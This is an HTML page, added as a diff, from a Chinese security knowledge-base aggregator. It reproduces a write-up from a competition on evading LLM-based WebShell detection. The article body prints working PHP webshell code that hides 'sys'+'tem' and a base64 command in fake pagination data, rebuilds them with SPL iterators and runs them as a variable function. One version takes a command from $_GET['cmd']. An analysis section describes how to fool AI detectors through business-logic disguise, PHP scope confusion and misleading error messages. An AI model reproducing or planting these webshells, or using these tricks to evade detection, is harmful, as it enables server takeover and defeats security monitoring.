@@ -1,0 +1,305 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>大模型时代下WebShell的新型绕过技术（超详版） - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>大模型时代下WebShell的新型绕过技术（超详版）</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-12
+ · 作者：fastcoll111 · <a href="https://xz.aliyun.com/news/91140" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：防御规避        </div>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">一、攻击事件背景
+本文是一篇WebShell免杀/绕过技术的实战技术分享，场景为一场以&#34;绕过大模型（LLM）检测&#34;为核心的WebShell攻防比赛。随着大模型被应用于恶意代码检测，WebShell检测已从静态特征匹配升级为AI动态语义分析与数据流追踪。作者围绕比赛要求——既要接收外部可控参数执行系统命令，又要通过AI检测器的white/black判定——系统性探索了针对AI检测器的对抗性绕过手法，属于典型的防御规避与AI检测对抗研究。
+
+二、时间线
+1. 前期积累：作者已掌握利用内置函数解析正常业务逻辑、在业务逻辑中隐藏恶意代码再拼接执行的绕过手法；
+2. 第一次尝试：将分页数据结构中隐藏的base64参数直接替换为$_GET[&#39;cmd&#39;]实现外部传参，被AI判定为black——AI通过动态追踪发现外部参数流向命令执行点；删除($func)($arg)执行点后恢复white，证明检测锚定在&#34;外部输入→动态执行&#34;链路；
+3. 第二次尝试：将两段单独检测均为white的登录业务代码与分页数据代码直接拼接，仍被判定为black（代码混淆）；
+4. 思路拓展：提出三条新对抗路径——业务契合后门（让AI认为命令执行点是正常业务）、利用AI无法准确识别PHP作用域、利用代码报错信息诱导AI注意力偏移，并开始以订单查询业务作为伪装载体。
+
+三、攻击原理
+1. AI检测机制：检测器对代码执行动态污点追踪，持续监控$_GET/$_POST等外部输入，一旦参数流经可变函数调用点（如($func)($arg)形式），即判定为恶意；
+2. 载荷分散与重组：将恶意载荷拆解为&#39;sys&#39;、&#39;tem&#39;（拼接成system函数名）与base64编码的&#39;d2hvYW1p&#39;（解码为whoami），分散隐藏在模拟分页数据的hidden字段中，通过LimitIterator/ArrayIterator分页遍历提取，经implode拼接后以可变函数执行；
+3. 绕过核心：让外部参数隐藏于正常业务逻辑（登录表单的username/password/email、订单查询的action/order_id等）中，切断AI可识别的&#34;外部输入→命令执行&#34;污点传播链路，同时通过业务语义伪装使命令执行点呈现为正常业务调用。
+
+四、攻击详情
+- 原始WebShell：PaginatedData类的pages数组含7条记录，其中3条携带hidden字段（&#39;sys&#39;、&#39;tem&#39;、&#39;d2hvYW1p&#39;），分3页遍历收集函数名片段与参数，满足条件后执行($func)($arg)；
+- 外部传参改造：$cmd=$_GET[&#39;cmd&#39;]注入hidden字段实现外部可控命令执行，但直接改造会被AI动态追踪捕获；
+- 业务伪装载体：先后使用AI生成的登录业务（PDO参数化查询、password_verify校验）与订单查询业务（add/delete/query分支逻辑）作为外壳；值得注意的是AI生成的业务逻辑本身很多被判black，需人工修改才能通过检测；
+- 对抗细节：作者发现即使两段代码单独均为white，合并后仍因&#34;代码混淆&#34;被判black，反映出AI检测器对代码语义整体性的分析能力。
+
+五、攻击特征
+1. 载荷碎片化：恶意函数名与参数拆分存储于数据结构，规避完整恶意特征匹配；
+2. Base64编码隐藏命令参数；
+3. 滥用PHP SPL迭代器（LimitIterator、ArrayIterator）实现看似合法的载荷提取与重组；
+4. 以可变函数调用($func)($arg)作为最终命令执行点；
+5. 业务语义伪装：以登录、订单管理等真实业务逻辑包裹后门，使后门代码与业务代码语义契合；
+6. 针对AI检测器的专项对抗：利用大模型对PHP作用域识别的缺陷、通过报错信息诱导AI注意力偏移、构造对抗性代码使检测器误判；
+7. 整体体现了大模型检测与对抗样本之间的军备竞赛——攻击者不再仅对抗静态规则，而是针对AI检测器的语义理解弱点（作用域分析、注意力机制、污点追踪）设计绕过，属于AI安全领域中针对AI检测模型的对抗攻击（AI攻击）与经典防御规避技术的结合。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:45:18</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">前言
+前面提到一些webshell的绕过手法，就是利用一些内置的函数去解析正常的业务逻辑，在正常的业务逻辑里面隐藏我们的恶意代码，再通过特定函数去进行解析提取业务逻辑里面的恶意代码，再进行拼接，从而达到绕过AI检测的效果
+但是比赛的要求是这样的：
+我们需要从外部获取参数来控制命令执行，一开始我以为很简单，毕竟我都绕过了命令执行了，那接收参数这个不是简简单单吗？
+但是我想错了
+遇到的困难
+比如说下面这段：利用分页数据结构隐藏 payload 的高级 WebShell 后门。将恶意载荷分散在模拟的分页数据中，并通过
+LimitIterator
+和
+ArrayIterator
+进行分页提取与重组，最终动态执行系统命令
+&lt;?php
+// 模拟分页数据
+class PaginatedData {
+    private $pages = [
+        [&#39;id&#39; =&gt; 1, &#39;data&#39; =&gt; &#39;A&#39;],
+        [&#39;id&#39; =&gt; 2, &#39;data&#39; =&gt; &#39;B&#39;],
+        [&#39;id&#39; =&gt; 3, &#39;data&#39; =&gt; &#39;C&#39;, &#39;hidden&#39; =&gt; &#39;sys&#39;],
+        [&#39;id&#39; =&gt; 4, &#39;data&#39; =&gt; &#39;D&#39;, &#39;hidden&#39; =&gt; &#39;tem&#39;],
+        [&#39;id&#39; =&gt; 5, &#39;data&#39; =&gt; &#39;E&#39;],
+        [&#39;id&#39; =&gt; 6, &#39;data&#39; =&gt; &#39;F&#39;, &#39;hidden&#39; =&gt; &#39;d2hvYW1p&#39;],
+        [&#39;id&#39; =&gt; 7, &#39;data&#39; =&gt; &#39;G&#39;]
+    ];
+    
+    public function getPage($page, $perPage) {
+        $offset = ($page - 1) * $perPage;
+        return new LimitIterator(
+            new ArrayIterator($this-&gt;pages),
+            $offset,
+            $perPage
+        );
+    }
+}
+
+$dataSource = new PaginatedData();
+$funcParts = [];
+$arg = &#39;&#39;;
+
+// 模拟分页浏览
+for ($page = 1; $page &lt;= 3; $page++) {
+    $pageData = $dataSource-&gt;getPage($page, 3);
+    
+    foreach ($pageData as $item) {
+        if (isset($item[&#39;hidden&#39;])) {
+            if ($item[&#39;hidden&#39;] === &#39;sys&#39; || $item[&#39;hidden&#39;] === &#39;tem&#39;) {
+                $funcParts[] = $item[&#39;hidden&#39;];
+            } elseif (base64_decode($item[&#39;hidden&#39;]) !== false) {
+                $arg = base64_decode($item[&#39;hidden&#39;]);
+            }
+        }
+    }
+}
+
+// 如果收集完整，在最后一页处理后执行
+if (count($funcParts) &gt;= 2 &amp;&amp; $arg) {
+    $func = implode(&#39;&#39;, $funcParts);
+    if (function_exists($func)) {
+        ($func)($arg);
+    }
+}
+?&gt;
+一开始我的想法就是直接给
+[&#39;id&#39; =&gt; 6, &#39;data&#39; =&gt; &#39;F&#39;, &#39;hidden&#39; =&gt; &#39;d2hvYW1p&#39;]
+修改为
+[&#39;id&#39; =&gt; 6, &#39;data&#39; =&gt; &#39;F&#39;, &#39;hidden&#39; =&gt;$cmd ]
+这样一来就可以接收外部可控参数了
+最终代码：
+&lt;?php
+// 模拟分页数据
+$cmd=$_GET[&#39;cmd&#39;];
+class PaginatedData {
+    private $pages = [
+        [&#39;id&#39; =&gt; 1, &#39;data&#39; =&gt; &#39;A&#39;],
+        [&#39;id&#39; =&gt; 2, &#39;data&#39; =&gt; &#39;B&#39;],
+        [&#39;id&#39; =&gt; 3, &#39;data&#39; =&gt; &#39;C&#39;, &#39;hidden&#39; =&gt; &#39;sys&#39;],
+        [&#39;id&#39; =&gt; 4, &#39;data&#39; =&gt; &#39;D&#39;, &#39;hidden&#39; =&gt; &#39;tem&#39;],
+        [&#39;id&#39; =&gt; 5, &#39;data&#39; =&gt; &#39;E&#39;],
+        [&#39;id&#39; =&gt; 6, &#39;data&#39; =&gt; &#39;F&#39;, &#39;hidden&#39; =&gt; $cmd],
+        [&#39;id&#39; =&gt; 7, &#39;data&#39; =&gt; &#39;G&#39;]
+    ];
+    
+    public function getPage($page, $perPage) {
+        $offset = ($page - 1) * $perPage;
+        return new LimitIterator(
+            new ArrayIterator($this-&gt;pages),
+            $offset,
+            $perPage
+        );
+    }
+}
+
+$dataSource = new PaginatedData();
+$funcParts = [];
+$arg = &#39;&#39;;
+
+// 模拟分页浏览
+for ($page = 1; $page &lt;= 3; $page++) {
+    $pageData = $dataSource-&gt;getPage($page, 3);
+    
+    foreach ($pageData as $item) {
+        if (isset($item[&#39;hidden&#39;])) {
+            if ($item[&#39;hidden&#39;] === &#39;sys&#39; || $item[&#39;hidden&#39;] === &#39;tem&#39;) {
+                $funcParts[] = $item[&#39;hidden&#39;];
+            } elseif (base64_decode($item[&#39;hidden&#39;]) !== false) {
+                $arg = base64_decode($item[&#39;hidden&#39;]);
+            }
+        }
+    }
+}
+
+// 如果收集完整，在最后一页处理后执行
+if (count($funcParts) &gt;= 2 &amp;&amp; $arg) {
+    $func = implode(&#39;&#39;, $funcParts);
+    if (function_ex
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
